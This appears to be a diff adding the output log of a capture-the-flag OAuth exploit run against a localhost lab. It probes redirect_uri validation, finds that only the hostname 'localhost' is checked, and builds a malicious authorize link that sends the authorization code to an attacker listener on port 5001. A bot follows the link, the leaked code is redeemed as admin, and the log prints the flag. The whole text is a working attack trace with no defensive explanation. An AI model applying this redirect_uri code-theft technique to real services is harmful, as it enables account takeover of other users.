@@ -1,0 +1,12 @@
+[*] Probe redirect_uri validation with OUR OWN provider account (player)
+    http://evil.example/cb           -> 400 redirect_uri not allowed
+    http://localhost:5000/other      -> 302 http://localhost:5000/other?code=N_InnTyGBmvic5fS&state=
+    http://localhost:5001/collect    -> 302 http://localhost:5001/collect?code=e00S3xfrx8kRD4gJ&state=
+[*] Hostname 'localhost' is all that's checked: port and path are free -> our server is allowed
+    malicious link: http://localhost:5000/oauth/provider/authorize?client_id=shop&redirect_uri=http%3A%2F%2Flocalhost%3A5001%2Fcollect&state=x
+    bot: {'bot': 'visited'}
+    leaked: {'args': {'code': 'WjKh88BJLt539ISJ', 'state': 'x'}, 'body': '', 'path': '/collect?code=WjKh88BJLt539ISJ&state=x'}
+[*] Redeem the stolen code at the legitimate client callback
+    callback: logged in to client as admin
+    me: {'billing_token': 'FLAG{redirect_uri_host_check_only}', 'user': 'admin'}
+[+] FLAG: FLAG{redirect_uri_host_check_only}
